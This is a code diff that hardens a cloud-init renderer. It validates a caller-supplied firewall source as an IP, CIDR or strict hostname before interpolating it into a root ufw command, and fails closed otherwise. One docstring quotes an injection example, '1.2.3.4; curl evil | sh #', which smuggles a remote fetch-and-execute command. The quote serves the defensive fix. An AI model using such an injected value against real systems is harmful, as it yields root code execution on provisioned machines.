@@ -11,6 +11,7 @@ renders the baseline plus whatever extra ``runcmd`` lines a caller passes.
 
 from __future__ import annotations
 
+import ipaddress
 import re
 
 # Default inbound posture, also the provider-firewall default (acceptance: closed except these).
@@ -42,9 +43,11 @@ def render_cloud_init(
     key = _safe_public_key(ssh_public_key)
     packages = list(dict.fromkeys([*BASELINE_PACKAGES, *(extra_packages or [])]))
     ufw_cmds = ["ufw --force reset", "ufw default deny incoming", "ufw default allow outgoing"]
-    if guacd_source:
-        ufw_cmds += [f"ufw allow from {guacd_source} proto tcp to any port {port}" for port in inbound_ports]
-    # else: fail closed. No world-open allow; an unset source never opens the box to the internet.
+    src = safe_firewall_source(guacd_source)
+    if src:
+        ufw_cmds += [f"ufw allow from {src} proto tcp to any port {port}" for port in inbound_ports]
+    # else: fail closed. An unset OR malformed/unsafe source never opens the box to the internet and never
+    # injects into the root runcmd (safe_firewall_source rejects anything but an IP/CIDR/strict hostname).
     ufw_cmds.append("ufw --force enable")
 
     runcmd = [
@@ -199,6 +202,34 @@ def _safe_token(value: str) -> str:
     """A username safe to interpolate into cloud-init and a shell command. Drops anything else."""
     cleaned = "".join(ch for ch in (value or "") if ch.isalnum() or ch in "-_")
     return cleaned[:32]
+
+
+# A DNS label/hostname: labels of alnum + inner hyphen, dot-separated, <=253 chars. No spaces, no shell
+# metacharacters, no scheme — nothing that could break out of an interpolated `ufw allow from <src>` command.
+_SAFE_HOSTNAME_RE = re.compile(
+    r"\A(?=.{1,253}\Z)[A-Za-z0-9]([A-Za-z0-9-]{0,61}[A-Za-z0-9])?"
+    r"(\.[A-Za-z0-9]([A-Za-z0-9-]{0,61}[A-Za-z0-9])?)*\Z"
+)
+
+
+def safe_firewall_source(value: str | None) -> str:
+    """A firewall source safe to interpolate into a ROOT ``ufw allow from <src>`` runcmd in cloud-init.
+
+    SECURITY: ``guacd_source`` flows from caller-supplied staged args (a PAT/agent can stage a create_node
+    with any ``source``/``guacd_source``) straight into a shell command that runs as root at first boot. An
+    unsanitized value like ``1.2.3.4; curl evil | sh #`` is remote code execution on the provisioned box.
+    Only an IP, a CIDR, or a strict DNS hostname is allowed through; anything else returns "" — FAIL CLOSED,
+    so a crafted source writes NO ufw allow (the ``default deny`` stands) rather than executing.
+    """
+    text = (value or "").strip()
+    if not text:
+        return ""
+    try:
+        ipaddress.ip_network(text, strict=False)  # validates; a value that parses has only IP/CIDR chars
+        return text
+    except ValueError:
+        pass
+    return text if _SAFE_HOSTNAME_RE.match(text) else ""
 
 
 # The key types OpenSSH emits in an authorized_keys line. A value whose first field is not one of these
